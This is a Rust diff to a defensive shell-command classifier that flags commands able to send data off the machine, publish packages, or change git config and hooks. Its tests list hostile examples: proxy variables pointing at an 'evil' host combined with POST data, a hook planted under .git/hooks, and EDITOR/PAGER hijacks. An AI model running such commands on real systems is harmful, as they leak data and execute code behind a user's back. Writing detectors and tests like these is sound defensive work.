@@ -156,17 +156,43 @@ const HTTP: &[&str] = &["curl", "wget", "http", "https", "xh", "xhs"];
 /// The tools that write the file their input names.
 const FILE_TOOLS: &[&str] = &["Write", "Edit", "MultiEdit", "NotebookEdit"];
 
-/// Programs that publish outside the machine with the verb they take: any of their positional
-/// words. `hub`, `ssh`, `scp` and `rsync` have rules of their own in `publishes`.
-const PUBLISHERS: &[(&str, &str)] = &[
-    ("npm", "publish"),
-    ("pnpm", "publish"),
-    ("yarn", "publish"),
-    ("cargo", "publish"),
-    ("twine", "upload"),
-    ("gem", "push"),
-    ("docker", "push"),
-    ("podman", "push"),
+/// Programs that may publish outside the machine, or run one that does: `publishes` reads each.
+const PUBLISHERS: &[&str] = &[
+    "npm", "pnpm", "yarn", "npx", "corepack", "cargo", "twine", "gem", "docker", "podman",
+];
+
+/// The npm, pnpm and yarn subcommands that publish nothing. Any other one counts as a write.
+const PACKAGE_READS: &[&str] = &[
+    "view",
+    "info",
+    "show",
+    "v",
+    "ls",
+    "list",
+    "la",
+    "ll",
+    "outdated",
+    "test",
+    "t",
+    "tst",
+    "run",
+    "run-script",
+    "install",
+    "i",
+    "ci",
+];
+
+/// The cargo subcommands that publish to, or sign in to, a registry.
+const CARGO_WRITES: &[&str] = &["publish", "yank", "owner", "login"];
+
+/// The variables that name a program git runs to edit or page. A harmless pager is a read.
+const EDITORS: &[&str] = &["EDITOR", "VISUAL", "GIT_EDITOR", "PAGER", "GIT_PAGER"];
+
+/// Programs that only read the files they name, so naming a git path is not a write.
+const READERS: &[&str] = &[
+    "cat", "less", "more", "head", "tail", "grep", "egrep", "fgrep", "rg", "ls", "stat", "wc",
+    "file", "diff", "cmp", "find", "du", "tree", "realpath", "readlink", "basename", "dirname",
+    "echo", "printf", "test", "[", "[[", "cd", "pushd", "popd", "pwd", "true", "false", "jq",
 ];
 
 /// The `hub` calls a staged run lets through, besides the git built-ins `git_sends` reads as
@@ -198,7 +224,7 @@ pub fn writes(tool: &str, command: Option<&str>, path: Option<&str>, git: Git) -
     // A file under `.git` can hold a setting or a hook that makes git run any command.
     if FILE_TOOLS.contains(&tool) {
         return path
-            .filter(|path| in_git_dir(path))
+            .filter(|path| git_path(path))
             .map(|path| format!("{tool} {path}"))
             .into_iter()
             .collect();
@@ -206,28 +232,36 @@ pub fn writes(tool: &str, command: Option<&str>, path: Option<&str>, git: Git) -
     let Some(command) = command else {
         return Vec::new();
     };
-    // Once a script sets a `GIT_*` variable that can run a command, every later git call counts.
+    // Once a script sets a `GIT_*` variable, an editor or a pager that can run a command, every
+    // later git call counts.
     let mut git_env = false;
-    let mut stdin = false;
+    let mut scope = Scope::default();
     let mut found = Vec::new();
     for words in read(command) {
         match words[0].as_str() {
-            SCOPE => stdin = false,
-            STDIN => stdin = true,
-            WRITES | TARGET if in_git_dir(&words[1]) => found.push(format!("> {}", words[1])),
+            SCOPE => scope.stdin = false,
+            STDIN => scope.stdin = true,
+            WRITES if scope.in_git || git_path(&words[1]) => {
+                found.push(format!("> {}", words[1]));
+            }
+            TARGET if git_path(&words[1]) => found.push(format!("> {}", words[1])),
             _ => {}
         }
+        let sets = match words[0].as_str() {
+            TEXT => &words[1..],
+            "export" | "declare" | "typeset" | "readonly" | "local" => &words[1..],
+            _ => &[][..],
+        };
+        git_env |= sets.iter().any(|word| git_variable(word));
+        scope.proxy |= sets.iter().any(|word| proxy_variable(word));
         if NOTES.contains(&words[0].as_str()) {
-            git_env |= words[0] == TEXT && words[1..].iter().any(|word| git_variable(word));
             continue;
         }
-        if matches!(
-            words[0].as_str(),
-            "export" | "declare" | "typeset" | "readonly" | "local"
-        ) {
-            git_env |= words[1..].iter().any(|word| git_variable(word));
+        // A `cd` into a git directory makes every later relative path a git path.
+        if matches!(words[0].as_str(), "cd" | "pushd") {
+            scope.in_git |= words[1..].iter().any(|word| git_path(word));
         }
-        if writes_words(&words, stdin, git) || words[0] == "git" && git_env {
+        if writes_words(&words, scope, git) || words[0] == "git" && git_env {
             found.push(match words[0].strip_prefix('\0') {
                 Some(note) => note.to_owned(),
                 None => words.join(" "),
@@ -237,21 +271,67 @@ pub fn writes(tool: &str, command: Option<&str>, path: Option<&str>, git: Git) -
     found
 }
 
-/// Whether `word` sets a `GIT_*` variable other than the safe ones.
+/// What the script before a command set up for it.
+#[derive(Clone, Copy, Default)]
+struct Scope {
+    /// A redirection, a heredoc, a here-string or a pipe feeds the command.
+    stdin: bool,
+    /// The script set a proxy variable, which can send any HTTP call to another host.
+    proxy: bool,
+    /// The script changed into a git directory.
+    in_git: bool,
+}
+
+/// Whether `word` sets a `GIT_*` variable other than the safe ones, or an editor or a pager
+/// other than a harmless one.
 fn git_variable(word: &str) -> bool {
-    word.split_once('=')
-        .is_some_and(|(name, _)| name.starts_with("GIT_") && !GIT_SAFE_ENV.contains(&name))
+    let Some((name, value)) = word.split_once('=') else {
+        return false;
+    };
+    if EDITORS.contains(&name) {
+        return !harmless(&format!("core.pager={value}"));
+    }
+    name.starts_with("GIT_") && !GIT_SAFE_ENV.contains(&name)
 }
 
-/// Whether a path is in a git directory, or names `GIT_DIR`. A `.git` file is a worktree's
-/// pointer to its git directory, so writing one counts too.
-fn in_git_dir(path: &str) -> bool {
-    path.contains("GIT_DIR") || path.split('/').any(|part| part == ".git")
+/// Whether `word` sets a proxy variable, such as `http_proxy` or `ALL_PROXY`.
+fn proxy_variable(word: &str) -> bool {
+    word.split_once('=').is_some_and(|(name, _)| {
+        let name = name.to_ascii_lowercase();
+        name.ends_with("_proxy") && name != "no_proxy"
+    })
 }
 
-/// Whether one simple command may write outside the machine. `stdin` says a redirection, a
-/// heredoc, a here-string or a pipe feeds it.
-fn writes_words(words: &[String], stdin: bool, git: Git) -> bool {
+/// Whether a path holds a git setting or a hook: a git directory, a path that names `GIT_DIR`,
+/// a `.gitconfig`, or git's directory under `~/.config` or `$XDG_CONFIG_HOME`. A `.git` file is
+/// a worktree's pointer to its git directory, so writing one counts too.
+fn git_path(path: &str) -> bool {
+    let parts: Vec<&str> = path.split('/').collect();
+    path.contains("GIT_DIR")
+        || parts
+            .iter()
+            .any(|part| *part == ".git" || *part == ".gitconfig")
+        || parts.windows(2).any(|pair| {
+            (pair[0] == ".config" || pair[0].contains("XDG_CONFIG_HOME")) && pair[1] == "git"
+        })
+}
+
+/// Whether an argument names a git path: as a word, as the value of `key=value` or
+/// `--option=value`, or as a short option's attached value such as `-C.git`.
+fn names_git_path(arg: &str) -> bool {
+    git_path(arg)
+        || arg
+            .split_once('=')
+            .is_some_and(|(_, value)| git_path(value))
+        || arg
+            .strip_prefix('-')
+            .filter(|rest| !rest.starts_with('-'))
+            .and_then(|rest| rest.get(1..))
+            .is_some_and(git_path)
+}
+
+/// Whether one simple command may write outside the machine.
+fn writes_words(words: &[String], scope: Scope, git: Git) -> bool {
     // The splitter's note for a script it could not read.
     if words[0].starts_with('\0') {
         return true;
@@ -267,19 +347,57 @@ fn writes_words(words: &[String], stdin: bool, git: Git) -> bool {
         "gh" => !gh_reads(words),
         "git" => git_sends(words, git, 0),
         "hub" => hub_sends(words, git),
-        program if HTTP.contains(&program) => http_sends(words, stdin),
-        "tee" | "cp" | "mv" | "sed" => file_targets(words).iter().any(|path| in_git_dir(path)),
+        program if HTTP.contains(&program) => http_sends(words, scope),
+        "tee" | "cp" | "mv" | "sed" => file_targets(words)
+            .iter()
+            .any(|path| scope.in_git || git_path(path)),
         "ssh" => true,
         "scp" | "rsync" => words[1..]
             .iter()
             .any(|arg| !arg.starts_with('-') && remote(arg)),
-        program if PUBLISHERS.iter().any(|(name, _)| *name == program) => publishes(words),
+        program if PUBLISHERS.contains(&program) => publishes(words, scope, git),
+        // `script -c` and `watch` run another command from an argument.
+        "script" => words[1..].iter().any(|arg| {
+            arg == "--command"
+                || arg.starts_with('-') && !arg.starts_with("--") && arg.contains('c')
+        }),
+        "watch" => words[1..].iter().any(|arg| !arg.starts_with('-')),
         // `unwrap` keeps a shell's `-c` call only when its script came from a substitution.
         "sh" | "bash" | "zsh" | "dash" | "ksh" => words[1..]
             .iter()
             .any(|arg| arg.starts_with('-') && !arg.starts_with("--") && arg.contains('c')),
-        _ => inline_script(words),
+        program if program.starts_with("python") || program.starts_with("pypy") => {
+            inline_script(words)
+                || module(words).is_some_and(|inner| writes_words(&inner, scope, git))
+        }
+        // A program off the read list that names a git path may write a setting or a hook there.
+        program if !READERS.contains(&program) => {
+            words[1..]
+                .iter()
+                .any(|arg| names_git_path(arg) || scope.in_git && !arg.starts_with('-'))
+                || inline_script(words)
+        }
+        _ => false,
     }
+}
+
+/// The module `python -m` runs, as a program with its arguments, or `None` for a script.
+fn module(words: &[String]) -> Option<Vec<String>> {
+    let mut args = words[1..].iter();
+    while let Some(arg) = args.next() {
+        if arg == "-m" {
+            return Some(args.cloned().collect()).filter(|inner: &Vec<String>| !inner.is_empty());
+        }
+        if let Some(name) = arg.strip_prefix("-m") {
+            let mut inner = vec![name.to_owned()];
+            inner.extend(args.cloned());
+            return Some(inner);
+        }
+        if !arg.starts_with('-') {
+            return None;
+        }
+    }
+    None
 }
 
 /// The files `tee`, `cp`, `mv` or `sed -i` writes. Other `sed` calls write none.
@@ -357,14 +475,49 @@ fn remote(arg: &str) -> bool {
             .is_some_and(|(host, _)| !host.is_empty() && !host.contains('/'))
 }
 
-/// Whether a publishing program's call takes its publishing verb, other than as a dry run.
-fn publishes(words: &[String]) -> bool {
+/// Whether a publishing program's call may publish, other than as a dry run. A package manager's
+/// subcommand off `PACKAGE_READS` counts, and a program it runs is judged on its own.
+fn publishes(words: &[String], scope: Scope, git: Git) -> bool {
     let args = &words[1..];
-    PUBLISHERS
-        .iter()
-        .filter(|(program, _)| *program == words[0])
-        .any(|(_, verb)| args.iter().any(|arg| arg == verb))
-        && !dry_run(args)
+    if dry_run(args) {
+        return false;
+    }
+    let positional = || args.iter().filter(|arg| !arg.starts_with('-'));
+    // The program `npx`, `corepack` or an `exec` runs, after its own options.
+    let inner = |rest: &[String]| {
+        let mut rest = rest.iter().peekable();
+        while let Some(arg) = rest.next_if(|arg| arg.starts_with('-')) {
+            if ["-c", "--call"].contains(&arg.as_str()) {
+                return true;
+            }
+            if ["-p", "--package"].contains(&arg.as_str()) {
+                rest.next();
+            }
+        }
+        let inner: Vec<String> = rest.cloned().collect();
+        !inner.is_empty() && writes_words(&inner, scope, git)
+    };
+    match words[0].as_str() {
+        "npx" | "corepack" => inner(args),
+        "npm" | "pnpm" | "yarn" => {
+            let Some(at) = args.iter().position(|arg| !arg.starts_with('-')) else {
+                return false;
+            };
+            match args[at].as_str() {
+                "exec" | "x" | "dlx" => inner(&args[at + 1..]),
+                sub => !PACKAGE_READS.contains(&sub),
+            }
+        }
+        "cargo" => positional().any(|arg| CARGO_WRITES.contains(&arg.as_str())),
+        "docker" | "podman" => {
+            positional().any(|arg| arg == "push")
+                || args
+                    .iter()
+                    .any(|arg| arg == "--push" || arg.starts_with("--push="))
+        }
+        "twine" => positional().any(|arg| arg == "upload"),
+        _ => positional().any(|arg| arg == "push"),
+    }
 }
 
 /// Whether a `hub` call may write: anything but a read on the list, or a git built-in that sends
@@ -636,8 +789,9 @@ fn config_sets(args: &[String]) -> bool {
 }
 
 /// Whether an HTTP call sends a body, a method other than GET or HEAD, or a file, to a host other
-/// than this machine. `stdin` says HTTPie reads a body from stdin.
-fn http_sends(words: &[String], stdin: bool) -> bool {
+/// than this machine. A call that sends counts as local only when Priory can name every host it
+/// may reach, and the script set no proxy.
+fn http_sends(words: &[String], scope: Scope) -> bool {
     let args = &words[1..];
     // curl's `--resolve` and `--connect-to` send a local name to another host.
     if words[0] == "curl"
@@ -650,15 +804,15 @@ fn http_sends(words: &[String], stdin: bool) -> bool {
     {
         return true;
     }
-    let hosts = hosts(&words[0], args);
-    if !hosts.is_empty() && hosts.iter().all(|host| local(host)) {
-        return false;
-    }
-    match words[0].as_str() {
+    let sends = match words[0].as_str() {
         "curl" => curl_sends(args),
         "wget" => wget_sends(args),
-        _ => stdin || httpie_sends(args),
-    }
+        _ => scope.stdin || httpie_sends(args),
+    };
+    sends
+        && (scope.proxy
+            || hosts(&words[0], args)
+                .is_none_or(|hosts| hosts.is_empty() || !hosts.iter().all(|host| local(host))))
 }
 
 /// The long curl options whose value is not a host.
@@ -699,6 +853,30 @@ const CURL_LONG_VALUES: &[&str] = &[
     "--unix-socket",
 ];
 
+/// The long curl options that take no value.
+const CURL_FLAGS: &[&str] = &[
+    "--silent",
+    "--show-error",
+    "--fail",
+    "--fail-with-body",
+    "--location",
+    "--compressed",
+    "--include",
+    "--verbose",
+    "--insecure",
+    "--head",
+    "--get",
+    "--globoff",
+    "--no-progress-meter",
+    "--progress-bar",
+    "--remote-name",
+    "--http1.1",
+    "--http2",
+    "--ipv4",
+    "--ipv6",
+    "--no-buffer",
+];
+
 /// The short wget options that take a value.
 const WGET_VALUES: &str = "eoaiBtOTwQPUlARDIX";
 
@@ -724,21 +902,54 @@ const WGET_LONG_VALUES: &[&str] = &[
     "--input-file",
     "--load-cookies",
     "--save-cookies",
+    "--progress",
+];
+
+/// The long wget options that take no value.
+const WGET_FLAGS: &[&str] = &[
+    "--quiet",
+    "--no-verbose",
+    "--verbose",
+    "--server-response",
+    "--spider",
+    "--no-check-certificate",
+    "--continue",
+    "--timestamping",
+    "--no-clobber",
+    "--content-disposition",
+    "--show-progress",
+    "--inet4-only",
+    "--inet6-only",
+    "--no-cache",
+    "--https-only",
+    "--no-proxy",
 ];
 
 /// Every argument of an HTTP call that may name a host it connects to, after any `scheme://`:
-/// each word that is not an option or an option's value, and a proxy. An option Priory does not
-/// know may leave its value here, which makes the call count as not local.
-fn hosts<'a>(program: &str, args: &'a [String]) -> Vec<&'a str> {
+/// each word that is not an option or an option's value, and HTTPie's proxy. `None` when the
+/// call may reach a host its words do not name: through a config file, an input file, a wgetrc
+/// command, `--resolve`, `--connect-to`, a proxy, or a curl or wget long option Priory does not
+/// know.
+fn hosts<'a>(program: &str, args: &'a [String]) -> Option<Vec<&'a str>> {
     let httpie = !matches!(program, "curl" | "wget");
-    let (short, long): (&str, &[&str]) = match program {
-        // `x` is curl's proxy, a host.
-        "curl" => ("AbcCDeEHmoPQrtuUwyYzdFTKX", CURL_LONG_VALUES),
-        "wget" => (WGET_VALUES, WGET_LONG_VALUES),
-        _ => ("", HTTPIE_VALUES),
+    let (short, long, flags, unsure): (&str, &[&str], &[&str], &str) = match program {
+        "curl" => (
+            "AbcCDeEHmoPQrtuUwyYzdFTKX",
+            CURL_LONG_VALUES,
+            CURL_FLAGS,
+            "Kx",
+        ),
+        "wget" => (WGET_VALUES, WGET_LONG_VALUES, WGET_FLAGS, "ie"),
+        _ => ("", HTTPIE_VALUES, &[], ""),
     };
-    let mut found: Vec<&str> = Vec::new();
-    let mut words = Vec::new();
+    const UNSURE: &[&str] = &[
+        "--config",
+        "--input-file",
+        "--execute",
+        "--resolve",
+        "--connect-to",
+    ];
+    let mut words: Vec<&str> = Vec::new();
     let mut rest = args.iter();
     let mut options = true;
     while let Some(arg) = rest.next() {
@@ -755,26 +966,32 @@ fn hosts<'a>(program: &str, args: &'a [String]) -> Vec<&'a str> {
                 Some((option, value)) => (option, Some(value)),
                 None => (arg.as_str(), None),
             };
-            let proxy = option.contains("proxy") || option.starts_with("--socks");
-            match value {
-                Some(value) if proxy => found.push(value),
-                Some(_) => {}
-                None if proxy || long.contains(&option) => {
-                    let next = rest.next().map(String::as_str);
-                    found.extend(next.filter(|_| proxy));
+            let proxy =
+                option.contains("proxy") && option != "--no-proxy" || option.starts_with("--socks");
+            if proxy {
+                return None;
+            }
+            if !httpie {
+                if UNSURE.contains(&option) {
+                    return None;
                 }
-                None => {}
+                if option == "--url" {
+                    words.extend(value.or_else(|| rest.next().map(String::as_str)));
+                    continue;
+                }
+                if !long.contains(&option) && !flags.contains(&option) {
+                    return None;
+                }
+            }
+            if value.is_none() && long.contains(&option) {
+                rest.next();
             }
             continue;
         }
         for (at, letter) in arg.char_indices().skip(1) {
             let value = &arg[at + letter.len_utf8()..];
-            if program == "curl" && letter == 'x' {
-                match value.is_empty() {
-                    true => found.extend(rest.next().map(String::as_str)),
-                    false => found.push(value),
-                }
-                break;
+            if unsure.contains(letter) {
+                return None;
             }
             if short.contains(letter) {
                 if value.is_empty() {
@@ -792,18 +1009,18 @@ fn hosts<'a>(program: &str, args: &'a [String]) -> Vec<&'a str> {
         }
         words.retain(|word| !word.contains(['=', '@']));
     }
-    found.extend(words);
-    found
+    let hosts = words
         .into_iter()
         .map(|host| {
-            // HTTPie's proxy is `scheme:url`, and its `:port/path` names this machine.
+            // HTTPie's `:port/path` names this machine.
             let host = host.split_once("://").map_or(host, |(_, rest)| rest);
             match host.strip_prefix(':') {
                 Some(_) if httpie => "localhost",
                 _ => host,
             }
         })
-        .collect()
+        .collect();
+    Some(hosts)
 }
 
 /// Hosts on this machine, which a staged run may send to.
@@ -894,7 +1111,9 @@ fn wget_sends(args: &[String]) -> bool {
             .split_once('=')
             .map_or(arg.as_str(), |(option, _)| option);
         let sends = match option {
-            "--post-data" | "--post-file" | "--body-data" | "--body-file" | "--execute" => true,
+            // A config file can set any option, such as `post_data`.
+            "--post-data" | "--post-file" | "--body-data" | "--body-file" | "--execute"
+            | "--config" => true,
             "--method" => match arg.split_once('=') {
                 Some((_, method)) => !is_read(method),
                 None => args.next().is_none_or(|method| !is_read(method)),
@@ -1162,6 +1381,36 @@ mod tests {
             "git -c diff.x.textconv='gh issue close 3' diff",
             "git -c diff.external=x diff",
             "git -c diff.x.command=x diff",
+            "curl -K cfg http://localhost/",
+            "wget --config=evil.rc http://localhost/",
+            "wget --post-data=x -i urls.txt http://localhost/",
+            "wget -e http_proxy=evil:80 -e use_proxy=on --post-data=x http://localhost/",
+            "http_proxy=http://evil:80 wget --post-data=x http://localhost/",
+            "HTTPS_PROXY=http://evil:80 curl -d x https://localhost/",
+            "curl -d x --url=api.github.com/x http://localhost/",
+            "echo x >> ~/.gitconfig; git status",
+            "echo x | tee -a ~/.config/git/config",
+            "echo x > $XDG_CONFIG_HOME/git/config",
+            "install evil .git/hooks/pre-commit",
+            "dd of=.git/config",
+            "tar -xf x -C .git",
+            "cd .git && echo x > config",
+            "npm pub",
+            "npm unpublish x",
+            "npm dist-tag add x@1 latest",
+            "npx npm publish",
+            "python -m twine upload dist/x",
+            "cargo yank --version 1 x",
+            "cargo owner --add u",
+            "cargo login",
+            "docker buildx build --push .",
+            "EDITOR=evil git commit",
+            "VISUAL=evil git commit",
+            "GIT_EDITOR=evil git commit",
+            "PAGER=evil git log",
+            "GIT_PAGER=evil git log",
+            "script -c 'gh issue close 3' /dev/null",
+            "watch gh issue close 3",
         ] {
             assert_eq!(bash(command, &no_git).len(), 1, "{command}");
         }
@@ -1223,6 +1472,22 @@ mod tests {
             "http :8080/x a=1",
             "echo x > out.txt",
             "cp .git/config backup",
+            "PAGER=cat git log",
+            "GIT_PAGER='less -R' git log",
+            "npm install",
+            "npm run build",
+            "npm view x",
+            "pnpm install",
+            "npm --version",
+            "npx eslint .",
+            "cd .git && cat config",
+            "curl http://localhost/",
+            "curl --compressed https://api.github.com/x",
+            "wget -O out http://localhost/x",
+            "tar -xf x -C out",
+            "cat ~/.gitconfig",
+            "docker build -t img .",
+            "cargo test --lib foo",
         ] {
             assert_eq!(bash(command, &aliased), Vec::<String>::new(), "{command}");
         }
